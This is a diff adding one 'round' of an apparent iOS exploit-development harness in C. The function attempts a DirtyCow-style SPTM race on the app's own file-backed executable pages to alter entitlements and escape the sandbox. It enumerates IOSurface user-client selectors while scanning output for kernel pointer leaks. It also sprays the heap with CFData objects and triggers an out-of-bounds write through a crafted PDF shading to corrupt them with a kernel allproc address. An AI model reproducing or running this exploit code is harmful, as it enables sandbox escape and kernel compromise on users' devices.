@@ -38031,6 +38031,426 @@ void r570_iosurface_uaf_spray(void) {
 }
 
 /* ===================================================================
+ * Round 571: DirtyCow SPTM + IOKit Method Enumeration
+ *
+ * Two independent strategies:
+ *
+ * Phase A: "DirtyCow" variant — SPTM race on FILE-BACKED mappings.
+ *   MacDirtyCow (CVE-2022-46689) raced vm_fault to write to mapped
+ *   read-only files. Our SPTM race writes to RO anonymous pages at
+ *   ~50%. If it also works on file-backed pages, we can modify the
+ *   app's own entitlements/sandbox profile in memory → sandbox escape.
+ *
+ * Phase B: IOSurface user client method enumeration.
+ *   Directly call IOConnectCallMethod on the IOSurface user client
+ *   with every external method selector (0-100). Look for methods that:
+ *   - Accept pointer-sized scalar inputs (could be kernel addresses)
+ *   - Return unexpected data (kernel pointer leaks)
+ *   - Don't properly validate arguments (potential R/W primitives)
+ *
+ * Phase C: OOB-corrupted IOSurfaceRef — corrupt the client-side
+ *   IOSurface object's internal fields via heap OOB, then call
+ *   IOSurface APIs. If we corrupt the connection port or surface ID,
+ *   subsequent kernel calls use our corrupted values.
+ * =================================================================== */
+void r571_dirtycow_iokit(void) {
+    rlog("=== Round 571: DirtyCow SPTM + IOKit Method Enum ===\n\n");
+
+    if (!g_kaslr_computed) {
+        rlog("Computing KASLR slide first...\n");
+        extern void r560_kaslr_slide_compute(void);
+        r560_kaslr_slide_compute();
+    }
+    uint64_t target_allproc = g_kaslr_slide + 0xFFFFFFF00AC64000ULL;
+    rlog("Target allproc: 0x%016llx\n\n", (unsigned long long)target_allproc);
+
+    /* ============ Phase A: DirtyCow SPTM on file-backed pages ============ */
+    rlog("--- Phase A: DirtyCow SPTM race on file-backed mappings ---\n");
+    rlog("If SPTM race works on file-backed RO pages, we can modify\n");
+    rlog("our own binary/entitlements in memory → sandbox escape.\n\n");
+
+    /* Map our own executable read-only */
+    const char *exe_path = NULL;
+    uint32_t buf_size = 0;
+    _NSGetExecutablePath(NULL, &buf_size);
+    char *exe_buf = (char *)malloc(buf_size);
+    if (_NSGetExecutablePath(exe_buf, &buf_size) == 0) exe_path = exe_buf;
+    rlog("Executable: %s\n", exe_path ? exe_path : "(unknown)");
+
+    int dirtycow_works = 0;
+    if (exe_path) {
+        int fd = open(exe_path, O_RDONLY);
+        if (fd >= 0) {
+            struct stat st;
+            fstat(fd, &st);
+            size_t map_sz = (size_t)st.st_size;
+            if (map_sz > PAGE_SIZE * 4) map_sz = PAGE_SIZE * 4; /* just first few pages */
+
+            /* Map as private read-only (COW) */
+            void *mapped = mmap(NULL, map_sz, PROT_READ, MAP_PRIVATE, fd, 0);
+            rlog("Mapped %zu bytes at %p (MAP_PRIVATE|PROT_READ)\n", map_sz, mapped);
+
+            if (mapped != MAP_FAILED) {
+                /* Read original first 8 bytes */
+                uint64_t original = *(uint64_t *)mapped;
+                rlog("Original first qword: 0x%016llx\n", (unsigned long long)original);
+
+                /* Try SPTM race on this file-backed page */
+                mach_vm_address_t fpage = (mach_vm_address_t)mapped;
+
+                /* Set max protection to RW (this is the key — does it work on file-backed?) */
+                kern_return_t kr = mach_vm_protect(mach_task_self(), fpage, PAGE_SIZE, 1,
+                                                   VM_PROT_READ | VM_PROT_WRITE);
+                rlog("Set max_protection(RW) on file page: %s (kr=%d)\n",
+                     kr == KERN_SUCCESS ? "OK" : "FAILED", kr);
+
+                if (kr == KERN_SUCCESS) {
+                    kr = mach_vm_protect(mach_task_self(), fpage, PAGE_SIZE, 0, VM_PROT_READ);
+                    rlog("Set to READ-only: %s\n", kr == KERN_SUCCESS ? "OK" : "FAILED");
+
+                    sptm_race_ctx_t fctx1 = { .page = fpage, .running = 1, .core = 0 };
+                    sptm_race_ctx_t fctx2 = { .page = fpage, .running = 1, .core = 1 };
+                    pthread_t ft1, ft2;
+                    pthread_create(&ft1, NULL, sptm_read_thread, &fctx1);
+                    pthread_create(&ft2, NULL, sptm_write_thread, &fctx2);
+
+                    int fwins = 0;
+                    uint8_t test_val[8] = { 0xDE, 0xAD, 0xBE, 0xEF, 0xCA, 0xFE, 0xBA, 0xBE };
+                    for (int att = 0; att < 500; att++) {
+                        kr = mach_vm_write(mach_task_self(), fpage,
+                                           (vm_offset_t)test_val, 8);
+                        if (kr == KERN_SUCCESS) fwins++;
+                        usleep(50);
+                    }
+
+                    fctx1.running = 0;
+                    fctx2.running = 0;
+                    pthread_join(ft1, NULL);
+                    pthread_join(ft2, NULL);
+
+                    /* Check if the file page was modified */
+                    mach_vm_protect(mach_task_self(), fpage, PAGE_SIZE, 0,
+                                    VM_PROT_READ | VM_PROT_WRITE);
+                    uint64_t after = *(uint64_t *)mapped;
+                    rlog("SPTM race on file page: %d/500 wins\n", fwins);
+                    rlog("After race first qword: 0x%016llx\n", (unsigned long long)after);
+                    if (after != original) {
+                        rlog("*** DIRTYCOW WORKS! File page modified! ***\n");
+                        dirtycow_works = 1;
+                    } else if (fwins > 0) {
+                        rlog("Race wins but page unchanged — COW triggered (data in private copy)\n");
+                        /* Check if the PRIVATE copy has our data */
+                        if (after == 0xBEBAFECAEFBEADDEULL) {
+                            rlog("*** COW private copy has our data! ***\n");
+                            dirtycow_works = 2; /* COW variant */
+                        }
+                    } else {
+                        rlog("No race wins on file-backed page.\n");
+                    }
+                } else {
+                    rlog("Cannot set max_protection on file-backed page — expected.\n");
+                    rlog("Trying mmap(MAP_PRIVATE|PROT_READ|PROT_WRITE) instead...\n");
+
+                    /* Try mapping as RW private (COW) */
+                    void *rw_mapped = mmap(NULL, map_sz, PROT_READ | PROT_WRITE,
+                                           MAP_PRIVATE, fd, 0);
+                    if (rw_mapped != MAP_FAILED) {
+                        uint64_t rw_orig = *(uint64_t *)rw_mapped;
+                        rlog("RW MAP_PRIVATE at %p, original: 0x%016llx\n",
+                             rw_mapped, (unsigned long long)rw_orig);
+                        /* Write directly — does it affect the original RO mapping? */
+                        *(uint64_t *)rw_mapped = 0xDEADBEEFCAFEBABEULL;
+                        uint64_t ro_check = *(uint64_t *)mapped;
+                        rlog("After write to RW copy, RO mapping reads: 0x%016llx\n",
+                             (unsigned long long)ro_check);
+                        if (ro_check == 0xDEADBEEFCAFEBABEULL) {
+                            rlog("*** RW COW WRITE VISIBLE IN RO MAPPING! ***\n");
+                            dirtycow_works = 3;
+                        } else {
+                            rlog("COW isolation intact — RO mapping unaffected.\n");
+                        }
+                        munmap(rw_mapped, map_sz);
+                    }
+                }
+                munmap(mapped, map_sz);
+            }
+            close(fd);
+        } else {
+            rlog("Cannot open executable: %s\n", strerror(errno));
+        }
+    }
+    free(exe_buf);
+    rlog("Phase A result: dirtycow_works=%d\n\n", dirtycow_works);
+    fflush(g_log);
+
+    /* ============ Phase B: IOSurface user client method enumeration ============ */
+    rlog("--- Phase B: IOSurface user client method enumeration ---\n");
+    rlog("Enumerate all IOSurface external method selectors (0-40)\n");
+    rlog("Call each with minimal args and log results.\n\n");
+
+    io_service_t service = IOServiceGetMatchingService(
+        kIOMasterPortDefault, IOServiceMatching("IOSurfaceRoot"));
+    rlog("IOSurfaceRoot service: 0x%x\n", service);
+
+    io_connect_t conn = IO_OBJECT_NULL;
+    kern_return_t kr = IO_OBJECT_NULL;
+    if (service != IO_OBJECT_NULL) {
+        kr = IOServiceOpen(service, mach_task_self(), 0, &conn);
+        rlog("IOServiceOpen: %s (kr=%d, conn=0x%x)\n",
+             kr == KERN_SUCCESS ? "OK" : "FAILED", kr, conn);
+        IOObjectRelease(service);
+    }
+
+    if (conn != IO_OBJECT_NULL) {
+        /* Known IOSurface selectors:
+         * 0: s_create_surface
+         * 1: s_release_surface
+         * 6: s_increment_use_count
+         * 7: s_decrement_use_count
+         * 9: s_set_value
+         * 10: s_get_value
+         * 11: s_remove_value
+         * 12: s_set_compressed_tile_data_region
+         * 13: s_get_compressed_tile_data_region
+         * 17: s_set_notify_port (takes mach port)
+         */
+
+        for (uint32_t sel = 0; sel <= 40; sel++) {
+            /* Try with no arguments first */
+            uint64_t out_scalars[16] = {0};
+            uint32_t out_scalar_cnt = 16;
+            uint8_t out_struct[4096] = {0};
+            size_t out_struct_sz = sizeof(out_struct);
+
+            kr = IOConnectCallMethod(conn, sel,
+                                     NULL, 0,       /* no input scalars */
+                                     NULL, 0,       /* no input struct */
+                                     out_scalars, &out_scalar_cnt,
+                                     out_struct, &out_struct_sz);
+
+            if (kr != 0xe00002c2 && kr != 0xe00002bc) {
+                /* Not "invalid selector" or "bad argument" — interesting! */
+                rlog("  Selector %2u: kr=0x%08x (%s)", sel, kr,
+                     kr == KERN_SUCCESS ? "SUCCESS" : "error");
+                if (out_scalar_cnt > 0) {
+                    rlog(" out_scalars[%u]:", out_scalar_cnt);
+                    for (uint32_t j = 0; j < out_scalar_cnt && j < 4; j++)
+                        rlog(" 0x%llx", (unsigned long long)out_scalars[j]);
+                }
+                if (out_struct_sz > 0 && out_struct_sz < 4096) {
+                    rlog(" out_struct[%zu]", out_struct_sz);
+                    /* Check for kernel pointers in output */
+                    uint64_t *sq = (uint64_t *)out_struct;
+                    for (size_t j = 0; j < out_struct_sz / 8 && j < 8; j++) {
+                        if ((sq[j] & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL)
+                            rlog(" KPTR@%zu=0x%llx", j*8, (unsigned long long)sq[j]);
+                        if ((sq[j] & 0xFFFFFFE000000000ULL) == 0xFFFFFFE000000000ULL)
+                            rlog(" HEAP@%zu=0x%llx", j*8, (unsigned long long)sq[j]);
+                    }
+                }
+                rlog("\n");
+            }
+        }
+        rlog("\n");
+
+        /* Now try selectors with scalar inputs (surface ID + allproc) */
+        rlog("Phase B2: Try selectors with surface ID + kernel addr inputs\n");
+
+        /* Create a surface to get a valid ID */
+        int sw = 64, sh = 1, sbpr = sw * 4;
+        CFMutableDictionaryRef p = CFDictionaryCreateMutable(
+            NULL, 0, &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFNumberRef wn = CFNumberCreate(NULL, kCFNumberIntType, &sw);
+        CFNumberRef hn = CFNumberCreate(NULL, kCFNumberIntType, &sh);
+        CFNumberRef bn = CFNumberCreate(NULL, kCFNumberIntType, &sbpr);
+        int pf = 0x42475241;
+        CFNumberRef pfn = CFNumberCreate(NULL, kCFNumberIntType, &pf);
+        int as_val = sbpr * sh;
+        CFNumberRef asn = CFNumberCreate(NULL, kCFNumberIntType, &as_val);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceWidth"), wn);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceHeight"), hn);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceBytesPerRow"), bn);
+        CFDictionarySetValue(p, CFSTR("IOSurfacePixelFormat"), pfn);
+        CFDictionarySetValue(p, CFSTR("IOSurfaceAllocSize"), asn);
+        IOSurfaceRef test_surf = IOSurfaceCreate(p);
+        CFRelease(p); CFRelease(wn); CFRelease(hn); CFRelease(bn);
+        CFRelease(pfn); CFRelease(asn);
+
+        uint32_t surf_id = 0;
+        if (test_surf) {
+            surf_id = IOSurfaceGetID(test_surf);
+            rlog("Test surface ID: %u\n", surf_id);
+        }
+
+        /* Try s_get_value (sel 10) with surface ID — might leak kernel data */
+        uint64_t in_scalars[6] = { surf_id, 0, 0, 0, 0, 0 };
+        uint64_t out_scalars2[16] = {0};
+        uint32_t out_cnt2 = 16;
+        uint8_t out_buf2[4096] = {0};
+        size_t out_sz2 = sizeof(out_buf2);
+
+        /* Selector 10: s_get_value — expects surface_id + key */
+        kr = IOConnectCallMethod(conn, 10,
+                                 in_scalars, 1,
+                                 "Marker", 7,
+                                 out_scalars2, &out_cnt2,
+                                 out_buf2, &out_sz2);
+        rlog("s_get_value(surf=%u, key='Marker'): kr=0x%08x", surf_id, kr);
+        if (kr == KERN_SUCCESS) {
+            rlog(" out_scalars[%u] out_struct[%zu]", out_cnt2, out_sz2);
+            /* Scan for kernel pointers */
+            uint64_t *sq = (uint64_t *)out_buf2;
+            for (size_t j = 0; j < out_sz2 / 8 && j < 16; j++) {
+                if ((sq[j] & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL)
+                    rlog("\n    KPTR at offset %zu: 0x%016llx", j*8, (unsigned long long)sq[j]);
+            }
+        }
+        rlog("\n");
+
+        /* Try selector 12/13: compressed tile data — might take large buffers */
+        for (uint32_t sel = 12; sel <= 13; sel++) {
+            uint64_t tile_in[6] = { surf_id, 0, 0, 0x1000, 0, 0 };
+            uint8_t tile_out[4096] = {0};
+            size_t tile_out_sz = sizeof(tile_out);
+            uint64_t tile_out_scalars[8] = {0};
+            uint32_t tile_out_cnt = 8;
+
+            kr = IOConnectCallMethod(conn, sel,
+                                     tile_in, 4,
+                                     NULL, 0,
+                                     tile_out_scalars, &tile_out_cnt,
+                                     tile_out, &tile_out_sz);
+            if (kr != 0xe00002c2) {
+                rlog("Selector %u (tile): kr=0x%08x", sel, kr);
+                if (tile_out_cnt > 0 || tile_out_sz > 0) {
+                    rlog(" scalars[%u] struct[%zu]", tile_out_cnt, tile_out_sz);
+                    uint64_t *sq = (uint64_t *)tile_out;
+                    for (size_t j = 0; j < tile_out_sz / 8 && j < 8; j++) {
+                        if ((sq[j] & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL)
+                            rlog(" KPTR@%zu", j*8);
+                    }
+                }
+                rlog("\n");
+            }
+        }
+
+        /* Try selector 17: s_set_notify_port — might give us a notification port */
+        {
+            mach_port_t notify_port;
+            mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &notify_port);
+            kr = IOConnectSetNotificationType(conn, 0, notify_port, 0);
+            rlog("IOConnectSetNotificationType: kr=0x%08x\n", kr);
+            if (kr == KERN_SUCCESS) {
+                rlog("  Notification port set! Triggering activity...\n");
+                /* Do something that might trigger a notification */
+                if (test_surf) {
+                    uint64_t val = 0x4242;
+                    CFDataRef d = CFDataCreate(NULL, (const uint8_t *)&val, 8);
+                    IOSurfaceSetValue(test_surf, CFSTR("Trigger"), d);
+                    CFRelease(d);
+                }
+                /* Check for notification */
+                struct {
+                    mach_msg_header_t hdr;
+                    uint8_t body[4096];
+                } nmsg;
+                memset(&nmsg, 0, sizeof(nmsg));
+                kr = mach_msg(&nmsg.hdr, MACH_RCV_MSG | MACH_RCV_TIMEOUT,
+                              0, sizeof(nmsg), notify_port, 100, MACH_PORT_NULL);
+                if (kr == KERN_SUCCESS) {
+                    rlog("  Got notification! msgh_id=0x%x size=%u\n",
+                         nmsg.hdr.msgh_id, nmsg.hdr.msgh_size);
+                    uint64_t *nq = (uint64_t *)nmsg.body;
+                    for (int j = 0; j < 8; j++) {
+                        if ((nq[j] & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL)
+                            rlog("  KPTR in notification at %d: 0x%016llx\n",
+                                 j*8, (unsigned long long)nq[j]);
+                    }
+                } else {
+                    rlog("  No notification received (kr=0x%08x)\n", kr);
+                }
+            }
+            mach_port_deallocate(mach_task_self(), notify_port);
+        }
+
+        if (test_surf) CFRelease(test_surf);
+        IOServiceClose(conn);
+    }
+    fflush(g_log);
+
+    /* ============ Phase C: OOB-corrupted CFData pointer ============ */
+    rlog("\n--- Phase C: Heap spray + OOB to corrupt CFData buffer ptr ---\n");
+    rlog("If we corrupt a CFData's internal buffer pointer before it's\n");
+    rlog("passed to IOSurfaceSetValue, the kernel copies FROM our\n");
+    rlog("corrupted address (still userspace, but controlled).\n\n");
+
+    /* Spray CFData objects in the same size class as CGShading buffer */
+    /* CGShading buffer = nout * 8. Use nout=32 → 256 bytes */
+    #define R571_NDATA 256
+    CFMutableDataRef datas[R571_NDATA];
+    int spray_created = 0;
+    for (int i = 0; i < R571_NDATA; i++) {
+        datas[i] = CFDataCreateMutable(NULL, 256);
+        if (!datas[i]) continue;
+        CFDataSetLength(datas[i], 256);
+        uint8_t *bp = CFDataGetMutableBytePtr(datas[i]);
+        /* Fill with sentinel pattern including index */
+        memset(bp, 0x41, 256);
+        uint64_t *q = (uint64_t *)bp;
+        q[0] = 0xDEAD571000000000ULL | (uint64_t)i;
+        q[1] = target_allproc;
+        spray_created++;
+    }
+    rlog("Sprayed %d CFMutableData objects (256 bytes each)\n", spray_created);
+
+    /* Free alternating to create holes */
+    for (int i = 0; i < R571_NDATA; i += 2) {
+        if (datas[i]) { CFRelease(datas[i]); datas[i] = NULL; }
+    }
+    rlog("Freed 128 alternating — holes ready for CGShading buffer\n");
+
+    /* Trigger OOB with small nout to match 256-byte size class */
+    extern CFDataRef pdf_build_shading_pdf(int vpr, int rows, int nout,
+                                            int target_index, uint64_t target_bits,
+                                            int use_cmyk);
+    /* nout=32 → buffer = 32*8 = 256 bytes, same size class as our CFData */
+    CFDataRef pdf = pdf_build_shading_pdf(130, 2, 32, 4, target_allproc, 0);
+    if (pdf) {
+        rlog("Triggered OOB with nout=32 (256-byte buffer)\n");
+
+        /* Check surviving CFData objects for corruption */
+        int corrupted = 0;
+        for (int i = 1; i < R571_NDATA; i += 2) {
+            if (!datas[i]) continue;
+            const uint8_t *bp = CFDataGetBytePtr(datas[i]);
+            uint64_t *q = (uint64_t *)bp;
+            uint64_t expected = 0xDEAD571000000000ULL | (uint64_t)i;
+            if (q[0] != expected) {
+                corrupted++;
+                if (corrupted <= 8)
+                    rlog("  CFData[%d] CORRUPTED: [0]=0x%016llx (was 0x%016llx)\n",
+                         i, (unsigned long long)q[0], (unsigned long long)expected);
+                if ((q[0] & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL)
+                    rlog("    ^^^ KERNEL POINTER in corrupted data! ^^^\n");
+            }
+        }
+        rlog("Phase C: %d/%d CFData objects corrupted by OOB\n",
+             corrupted, spray_created / 2);
+
+        CFRelease(pdf);
+    } else {
+        rlog("OOB PDF creation failed\n");
+    }
+
+    /* Cleanup */
+    for (int i = 0; i < R571_NDATA; i++) {
+        if (datas[i]) CFRelease(datas[i]);
+    }
+
+    rlog("\n=== Round 571 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
